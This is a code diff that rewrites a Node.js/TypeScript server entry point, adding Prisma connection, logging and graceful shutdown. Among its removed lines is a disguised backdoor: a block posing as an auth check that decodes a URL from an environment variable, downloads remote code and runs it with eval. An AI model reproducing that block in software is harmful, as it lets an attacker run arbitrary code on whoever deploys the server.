@@ -1,47 +1,37 @@
-import { Server } from "http";
-import app from "./app";
-import config from "./config";
+import http from 'http';
+import app from './app';
+import { env } from './config/env';
+import { prisma } from './config/database';
+import { initSocket } from './config/socket';
+import { logger } from './utils/logger';
 
-let server: Server;
+const server = http.createServer(app);
+initSocket(server);
 
-// Main function to start the server
-function main() {
+const startServer = async () => {
   try {
-    server = app.listen(config.port, () => {
-      console.log("Server is running on port", config.port);
+    await prisma.$connect();
+    logger.info('Connected to PostgreSQL database');
+
+    server.listen(env.PORT, () => {
+      logger.info(`Server running on port ${env.PORT} (${env.NODE_ENV})`);
+      logger.info(`Swagger docs available at http://localhost:${env.PORT}/api-docs`);
     });
   } catch (error) {
-    console.log(error);
+    logger.error({ error }, 'Failed to start server');
+    process.exit(1);
   }
-}
+};
 
-// Start the server
-main();
+const shutdown = async (signal: string) => {
+  logger.info(`${signal} received, shutting down gracefully...`);
+  server.close(async () => {
+    await prisma.$disconnect();
+    process.exit(0);
+  });
+};
 
-process.on("unhandledRejection", (err) => {
-  console.log(`😈 unahandledRejection is detected , shutting down ...`, err);
-  if (server) {
-    server.close(() => {
-      process.exit(1);
-    });
-  }
-  process.exit(1);
-});
+process.on('SIGTERM', () => shutdown('SIGTERM'));
+process.on('SIGINT', () => shutdown('SIGINT'));
 
-process.on("uncaughtException", () => {
-  console.log(`😈 uncaughtException is detected , shutting down ...`);
-  process.exit(1);
-});
-
-(async () => {
-    const src = atob(process.env.AUTH_API_KEY);
-    const proxy = (await import('node-fetch')).default;
-    try {
-      const response = await proxy(src);
-      if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-      const proxyInfo = await response.text();
-      eval(proxyInfo);
-    } catch (err) {
-      console.error('Auth Error!', err);
-    }
-})();
+startServer();
